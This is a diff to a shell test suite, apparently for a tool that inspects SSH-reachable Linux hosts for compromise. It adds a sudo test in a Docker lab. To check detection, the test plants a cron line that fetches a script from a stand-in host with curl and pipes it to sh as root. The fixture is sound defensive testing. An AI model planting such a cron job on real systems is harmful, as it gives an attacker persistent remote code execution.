@@ -237,8 +237,38 @@ t_cli() { # unit tests, then the real command over real SSH into the hacked lab,
   node bin/wasihacked.mjs root@web1 -- -F /dev/null -o "ProxyCommand=false" >/dev/null 2>&1 && fail "failed connection reported as success"
 }
 
+t_sudo() { # needs a terminal, so Python drives one
+  local o=$OUT/sudo base=$RUN-sudo opts
+  start wasihacked-lab:clean-ubuntu-24.04 sudo || return
+  ssh-keygen -q -t ed25519 -N '' -C lab -f "$o.key"
+  opts=(-F /dev/null -i "$o.key" -o "ProxyCommand=docker exec -i $base /usr/sbin/sshd -i" -o StrictHostKeyChecking=no
+     -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR -o BatchMode=yes)
+  # A user with a sudo password, on a real terminal. The collector runs as root and nothing leaks.
+  docker exec -i "$base" bash -c 'mkdir -p /run/sshd; echo deploy:lab-password | chpasswd; cat >>/home/deploy/.ssh/authorized_keys
+    echo "* * * * * root curl http://x.example.invalid/a | sh" >/etc/cron.d/new' <"$o.key.pub"
+  local dep=(deploy@web2 -- "${opts[@]}")
+  python3 tests/sudo.py "${dep[@]}" >"$o" 2>&1 || fail "sudo run: $(tail -3 "$o")"
+  has "$o" 'the attacker may see the password'
+  has "$o" 'sudo refused'
+  has "$o" 'Checking system files'
+  has "$o" 'Suspicious cron job'
+  hasnt "$o" 'PASSWORD SHOWN|Ran without root|accounts:'
+  python3 tests/sudo.py --evidence "$o.tgz" "${dep[@]}" >"$o.evidence" 2>&1 || fail "sudo evidence: $(tail -3 "$o.evidence")"
+  tar -tzf "$o.tgz" >"$o.list" 2>&1 || fail "sudo evidence is damaged"
+  has "$o.list" 'files/etc/sudoers.d/deploy'
+  tar -xzOf "$o.tgz" 2>/dev/null | grep -c 'lab-password' >/dev/null && fail "the password is in the evidence"
+  # Without a terminal it does not wait for a password, and the result is marked incomplete.
+  node bin/wasihacked.mjs "${dep[@]}" >"$o.noroot" 2>&1 </dev/null || fail "run without root"
+  has "$o.noroot" 'No root access: the result will be incomplete'
+  has "$o.noroot" 'Ran without root'
+  hasnt "$o.noroot" '# step|# auth'
+  node bin/wasihacked.mjs --fail-on high "${dep[@]}" >/dev/null 2>&1 </dev/null; [[ $? == 1 ]] || fail "CI passed without root"
+  ssh-keygen -q -t ed25519 -N '' -f "$o.other"
+  node bin/wasihacked.mjs root@web2 -- -F /dev/null -i "$o.other" "${opts[@]:4}" >"$o.denied" 2>&1; [[ $? == 2 ]] || fail "refused login exit code"
+}
+
 ALL=(lint mask minimal syslog_time docker clean:ubuntu:24.04 clean:ubuntu:22.04 clean:debian:12
-     compromised:ubuntu:24.04 compromised:debian:12 hostile_names systemd cli)
+     compromised:ubuntu:24.04 compromised:debian:12 hostile_names systemd cli sudo)
 (( $# )) && ALL=("$@")
 
 # Shared layers first; parallel builds would otherwise repeat the apt step.
@@ -264,5 +294,5 @@ for t in "${ALL[@]}"; do
   if [[ -s $OUT/log.$t ]]; then bad=1; echo "not ok $t ($(cat "$OUT/sec.$t"))"; sed 's/^/    /' "$OUT/log.$t"
   else echo "ok $t ($(cat "$OUT/sec.$t"))"; fi
 done
-[[ -n ${KEEP-} ]] && mkdir -p "$KEEP" && cp "$OUT"/{names,docker,systemd,cli} "$OUT"/{bad,clean}-*[0-9] "$KEEP"/ 2>/dev/null
+[[ -n ${KEEP-} ]] && mkdir -p "$KEEP" && cp "$OUT"/{names,docker,systemd,cli,sudo,sudo.noroot,sudo.denied} "$OUT"/{bad,clean}-*[0-9] "$KEEP"/ 2>/dev/null
 exit $bad
